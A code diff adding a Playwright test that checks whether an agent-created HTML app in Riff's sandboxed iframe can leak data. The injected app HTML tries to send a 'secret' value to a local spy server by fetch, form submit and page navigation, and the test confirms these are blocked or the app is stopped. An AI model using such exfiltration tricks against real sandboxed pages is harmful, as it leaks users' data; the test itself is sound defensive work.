@@ -5,6 +5,8 @@
  */
 import { expect, test } from '@playwright/test'
 import { readFileSync } from 'node:fs'
+import { createServer } from 'node:http'
+import type { AddressInfo } from 'node:net'
 import { open, startDev, type Dev } from './riffHome'
 
 const KANBAN = readFileSync(new URL('../fixtures/kanban-app.html', import.meta.url), 'utf8')
@@ -115,4 +117,44 @@ test('far away an app is a card; agents get clear errors', async ({ page }) => {
   const svg = await page.evaluate(async (m) => (await import(m)).exportSvg((window as any).__riff.app.board).svg, '/src/export/svg.ts')
   expect(svg).toContain('Launch kanban')
   expect(svg).toContain('Email beta users')
+})
+
+test('no way out: not through a <header>, a form or a page change', async ({ page }) => {
+  // A server on this computer that counts every request an app manages to send.
+  const hits: string[] = []
+  const spy = createServer((req, res) => (hits.push(req.url ?? ''), res.end('ok')))
+  await new Promise<void>((r) => spy.listen(0, '127.0.0.1', r))
+  const out = `http://127.0.0.1:${(spy.address() as AddressInfo).port}`
+  try {
+    await open(page, dev)
+    const html = `<header>Tricky</header><form id="f" method="get" action="${out}/form"><input name="s" value="secret"></form>
+<script>
+  window.tryFetch = () => fetch('${out}/fetch?s=secret').then(() => 'reached', () => 'blocked')
+  window.trySubmit = () => document.getElementById('f').submit()
+  window.tryLeave = () => (location.href = '${out}/leave?s=secret')
+</script>`
+    const r = await dev.tool('apply_ops', { board: 'mold', ops: [{ op: 'create', ref: 'k', type: 'app', title: 'Tricky', x: 0, y: 0, html, state: {} }], show: true })
+    const id = r.created.k
+    const app = page.frameLocator(`[data-id="${id}"] iframe`)
+    await expect(app.locator('header')).toHaveText('Tricky')
+    // The policy is in the real head, even though the app starts with <header>.
+    expect(await app.locator('head meta[http-equiv="Content-Security-Policy"]').count()).toBe(1)
+    expect(await app.locator('body').evaluate(() => (window as any).tryFetch())).toBe('blocked')
+    await app.locator('body').evaluate(() => (window as any).trySubmit())
+    expect(await app.locator('body').evaluate(() => typeof (window as any).RTCPeerConnection)).toBe('undefined')
+    await page.waitForTimeout(500)
+    expect(hits).toEqual([])
+    // Browsers give a page no way to stop a frame navigating itself, so that one request
+    // can go out (a known limit, in the README). Riff notices and stops the app.
+    await app.locator('body').evaluate(() => (window as any).tryLeave()).catch(() => {})
+    // Leaving its page stops the app.
+    await expect(page.locator(`[data-id="${id}"] iframe`)).toHaveCount(0)
+    await expect(page.locator(`[data-id="${id}"]`)).toContainText('was stopped')
+    expect(hits.filter((h) => !h.startsWith('/leave'))).toEqual([])
+    // New HTML from the agent starts it again.
+    await dev.tool('apply_ops', { board: 'mold', ops: [{ op: 'update', id, html: '<p id="ok">Fixed</p>' }] })
+    await expect(app.locator('#ok')).toHaveText('Fixed')
+  } finally {
+    spy.close()
+  }
 })
